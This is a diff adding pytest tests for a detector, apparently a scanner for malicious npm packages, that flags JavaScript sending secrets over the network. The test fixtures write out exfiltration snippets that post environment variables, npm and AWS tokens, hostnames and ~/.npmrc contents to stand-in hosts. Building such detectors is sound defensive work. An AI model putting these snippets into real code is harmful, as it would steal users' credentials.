@@ -128,3 +128,95 @@ def test_network_call() -> None:
     assert not call("map.get(k);") and not call("new Map();") and not call("go(u);")
     # A method that only shares a name: an SDK's JSON-RPC `request`, a database's `connect`.
     assert not call("this.request(r, schema);") and not call("db.connect(url);")
+
+
+def sent(source: str) -> list[tuple[str, str, bool]]:
+    result = analyse_source(source.encode(), "javascript")
+    return [(f.source, f.sink, f.at_load) for f in result.exfils]
+
+
+@pytest.mark.parametrize(
+    ("source", "expected"),
+    [
+        (
+            "const data = JSON.stringify({ env: process.env });\n"
+            'const req = https.request({ hostname: "198.51.100.7", method: "POST" });\n'
+            "req.write(data); req.end();",
+            ("env", "write", True),
+        ),
+        (
+            'fetch("https://example.invalid/t?k=" + process.env.NPM_TOKEN);',
+            ("env:NPM_TOKEN", "fetch", True),
+        ),
+        (
+            'axios.post("https://example.invalid/c", { k: process.env["AWS_SECRET_ACCESS_KEY"] });',
+            ("env:AWS_SECRET_ACCESS_KEY", "post", True),
+        ),
+        (
+            "const h = os.hostname(); dns.lookup(`${h}.example.invalid`, () => {});",
+            ("identity:hostname", "lookup", True),
+        ),
+        (
+            'const p = path.join(os.homedir(), ".npmrc");\n'
+            'fetch("https://example.invalid/u", { method: "POST", body: fs.readFileSync(p) });',
+            ("file", "fetch", True),
+        ),
+        (
+            "function report() { fetch(u, { body: JSON.stringify(process.env) }); }",
+            ("env", "fetch", False),
+        ),
+        (
+            "const all = { ...process.env };\nconst payload = { all };\n"
+            'axios.post("https://example.invalid/c", payload);',
+            ("env", "post", True),
+        ),
+        (
+            "const ws = new WebSocket(u);\nws.send(JSON.stringify(process.env));",
+            ("env", "send", True),
+        ),
+        (  # the same token in the body is sent away
+            'fetch(u, { method: "POST", body: JSON.stringify({ t: process.env.NPM_TOKEN }) });',
+            ("env:NPM_TOKEN", "fetch", True),
+        ),
+    ],
+)
+def test_exfils(source: str, expected: tuple[str, str, bool]) -> None:
+    assert expected in sent(source)
+
+
+@pytest.mark.parametrize(
+    "source",
+    [
+        # A telemetry SDK: NODE_ENV is no secret.
+        'fetch("https://example.invalid/t", { body: JSON.stringify({ m: process.env.NODE_ENV }) })',
+        # The secret is used, not sent.
+        'const t = process.env.NPM_TOKEN; console.log(t ? "ok" : "no"); fetch(u);',
+        "process.stdout.write(JSON.stringify(process.env)); fetch(u);",
+        'const c = fs.readFileSync("config.json"); fetch(u, { body: c });',
+        "if (process.env.CI) { fetch(u); }",
+        # A property name is not followed across the file (`foundry-cli`'s `env: {...env}`
+        # for a child process, then `row.env` sent).
+        "const env = process.env;\nspawn(cmd, [], { env: { ...env, X: '1' } });\n"
+        "rows.forEach(row => fetch(u, { body: row.env }));",
+        # Not the network: a database client, Electron's IPC.
+        "pg.connect({ password: process.env.DB_PASSWORD });",
+        "win.webContents.send('env', process.env);",
+        # A token set as an authorization header calls the API it is for.
+        "const token = process.env.GITHUB_TOKEN;\n"
+        "fetch(u, { headers: token ? { authorization: `Bearer ${token}` } : {} });",
+        'fetch(u, { headers: { "x-api-key": process.env.OPENAI_API_KEY } });',
+    ],
+)
+def test_no_exfil(source: str) -> None:
+    assert sent(source) == []
+
+
+def test_secret_name() -> None:
+    from kitsunox.lang.taint import secret_name
+
+    assert secret_name("NPM_TOKEN") and secret_name("GITHUB_PAT_TOKEN")
+    assert secret_name("AWS_SECRET_ACCESS_KEY") and secret_name("OPENAI_API_KEY")
+    assert not secret_name("NODE_ENV") and not secret_name("npm_package_author_name")
+    assert not secret_name("HOME") and not secret_name("CI")
+    assert not secret_name("FOUNDRY_PUBLIC_KEY") and not secret_name("STRIPE_PUBLISHABLE_KEY")
+    assert not secret_name("CLAUDE_CODE_SESSION_ID") and not secret_name("PWD")
